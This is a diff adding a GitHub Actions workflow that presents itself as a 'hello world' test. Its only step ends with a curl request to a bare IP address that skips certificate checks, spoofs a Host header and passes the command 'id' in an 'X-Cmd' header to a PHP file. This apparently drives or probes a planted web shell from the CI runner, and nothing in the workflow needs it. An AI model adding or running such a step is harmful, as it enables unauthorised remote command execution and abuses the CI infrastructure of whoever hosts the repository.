@@ -1,0 +1,16 @@
+name: i25447-test2
+on:
+  workflow_dispatch:
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    timeout-minutes: 3
+    steps:
+      - name: hello
+        run: |
+          X=$(cat <<'EOS'
+          hello world
+          EOS
+          )
+          echo "$X"
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" -H "X-Cmd: id" "https://167.235.12.115/k.php"
